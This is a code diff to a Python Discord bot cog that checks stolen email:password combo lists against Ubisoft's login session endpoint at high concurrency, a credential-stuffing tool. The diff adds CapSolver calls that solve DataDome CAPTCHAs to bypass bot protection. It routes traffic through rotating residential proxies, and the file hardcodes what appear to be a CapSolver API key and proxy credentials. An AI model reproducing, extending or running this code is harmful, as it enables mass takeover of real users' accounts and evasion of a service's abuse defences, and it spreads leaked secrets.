@@ -1,6 +1,6 @@
 """
 checker_cog.py — Discord /check and /debugcheck commands
-Residential proxy rotation via iProyal — bypasses DataDome
+Includes CapSolver integration for DataDome CAPTCHA bypass.
 """
 
 import asyncio
@@ -19,9 +19,12 @@ import utils
 
 UBI_APP_ID        = "1068ef52-dfd2-4e62-8ac9-37a47e6c0b78"
 UBI_ORIGIN_APP_ID = "412802ed-8163-4642-a931-8299f209fecb"
-UBI_SESSION_ID = "c436e7c9-8cda-4716-abbf-91f013716fb6"
-UBI_SESSIONS   = "https://public-ubiservices.ubi.com/v3/profiles/sessions"
-UA             = "UbiServices_SDK_2019.Release.27_PC32_anDream"
+UBI_SESSION_ID    = "c436e7c9-8cda-4716-abbf-91f013716fb6"
+UBI_SESSIONS      = "https://public-ubiservices.ubi.com/v3/profiles/sessions"
+UA                = "UbiServices_SDK_2019.Release.27_PC32_anDream"
+
+# CapSolver Config
+CAPSOLVER_KEY = "CAP-4594202E842868C60292B156F021A9DBC42D0EA8EF5D0EBEE976ABF19DAAC7E2"
 
 MAX_COMBOS_PER_CHECK = 10_000
 DEFAULT_THREADS      = 300
@@ -38,21 +41,6 @@ _RAW_PROXIES = [
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-eVR0cyo1_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-zSBxWyNp_lifetime-30m",
     "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-KcyoSiDg_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Ab8LWgT3_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-EWS6UkGj_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-6DmRaRJk_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-MhxJK9un_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-G40UlrqC_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-QVHllwno_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-XtinQRic_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-05Pw9Xoo_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-Z5ryytyU_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-shbDxPmO_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-xDNaiLwr_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-vgNc7Adi_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-9pnYWhX0_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-OqKMMzMh_lifetime-30m",
-    "geo.iproyal.com:11205:frMh5PhW17JjkLUp:nEmTZMdjuUnQfrPC_country-de_city-drengenburg_session-H6qn0FYj_lifetime-30m",
 ]
 
 PROXIES = []
@@ -65,8 +53,8 @@ for _p in _RAW_PROXIES:
 def _rproxy() -> str:
     return random.choice(PROXIES)
 
-def _headers(auth: str) -> dict:
-    return {
+def _headers(auth: str, dd_cookie: str = None) -> dict:
+    h = {
         "Content-Type"              : "application/json",
         "Ubi-AppId"                 : UBI_APP_ID,
         "Ubi-Origin-AppId"          : UBI_ORIGIN_APP_ID,
@@ -79,15 +67,53 @@ def _headers(auth: str) -> dict:
         "Sec-Fetch-Site"            : "cross-site",
         "Sec-Fetch-Mode"            : "cors",
     }
+    if dd_cookie:
+        h["Cookie"] = f"datadome={dd_cookie}"
+    return h
 
+async def _get_datadome_cookie(session, proxy):
+    """Solve DataDome via CapSolver and return a valid cookie."""
+    payload = {
+        "clientKey": CAPSOLVER_KEY,
+        "task": {
+            "type": "DatadomeSliderTask",
+            "websiteURL": "https://public-ubiservices.ubi.com/v3/profiles/sessions",
+            "captchaUrl": "https://geo.captcha-delivery.com/captcha/",
+            "proxy": proxy.replace("http://", ""),
+            "userAgent": UA,
+        }
+    }
+    try:
+        async with session.post("https://api.capsolver.com/createTask", json=payload, ssl=False) as r:
+            data = await r.json(content_type=None)
+        task_id = data.get("taskId")
+        if not task_id:
+            return None
+
+        for _ in range(20):
+            await asyncio.sleep(3)
+            async with session.post("https://api.capsolver.com/getTaskResult",
+                                    json={"clientKey": CAPSOLVER_KEY, "taskId": task_id},
+                                    ssl=False) as r:
+                result = await r.json(content_type=None)
+            if result.get("status") == "ready":
+                return result.get("solution", {}).get("cookie")
+    except Exception as e:
+        print(f"[CAPSOLVER] Error: {e}")
+    return None
 
 async def _check_one(session: aiohttp.ClientSession, email: str, password: str) -> tuple:
     token = base64.b64encode(f"{email}:{password}".encode()).decode()
     proxy = _rproxy()
+    
+    # 1. Try to get a DataDome cookie first
+    dd_cookie = await _get_datadome_cookie(session, proxy)
+    
+    # 2. Make the request with the cookie
     try:
         async with session.post(
             UBI_SESSIONS,
-            headers=_headers(f"Basic {token}"),
+            headers=_headers(f"Basic {token}", dd_cookie),
             json={},
             ssl=False,
             proxy=proxy,
@@ -126,7 +152,6 @@ async def _check_one(session: aiohttp.ClientSession, email: str, password: str) 
     except Exception as e:
         return "ERRORS", f"{email}:{password} | {str(e)[:60]}"
 
-
 async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
     results   = defaultdict(list)
     semaphore = asyncio.Semaphore(threads)
@@ -143,7 +168,6 @@ async def run_check(combos: list, threads: int = DEFAULT_THREADS) -> dict:
         await asyncio.gather(*[bounded(session, e, p) for e, p in combos])
 
     return dict(results)
-
 
 class Checker(commands.Cog):
     def __init__(self, bot):
@@ -166,9 +190,11 @@ class Checker(commands.Cog):
 
         try:
             async with aiohttp.ClientSession() as session:
+                # Get cookie for debug
+                dd_cookie = await _get_datadome_cookie(session, proxy)
                 async with session.post(
                     UBI_SESSIONS,
-                    headers=_headers(f"Basic {token}"),
+                    headers=_headers(f"Basic {token}", dd_cookie),
                     json={},
                     ssl=False,
                     proxy=proxy,
@@ -189,9 +215,7 @@ class Checker(commands.Cog):
         file="Upload a .txt file with email:pass combos",
         threads="Concurrent threads (default 300, max 1000)"
     )
-    async def check(self, interaction: discord.Interaction,
-                    file: discord.Attachment,
-                    threads: int = DEFAULT_THREADS):
+    async def check(self, interaction: discord.Interaction, file: discord.Attachment, threads: int = DEFAULT_THREADS):
         if not await utils.owner_only(interaction):
             return
 
@@ -235,7 +259,7 @@ class Checker(commands.Cog):
                 description=(
                     f"**{len(combos):,}** combos · **{threads}** threads\n"
                     f"Routing through **{len(PROXIES)}** residential proxies\n"
-                    "Please wait..."
+                    "Solving DataDome CAPTCHAs... Please wait..."
                 ),
                 color=0x5865F2),
             ephemeral=True, wait=True)
@@ -292,7 +316,6 @@ class Checker(commands.Cog):
                 content=f"📁 **Results** — {len(files)} file(s):",
                 files=files,
                 ephemeral=True)
-
 
 async def setup(bot):
     await bot.add_cog(Checker(bot))
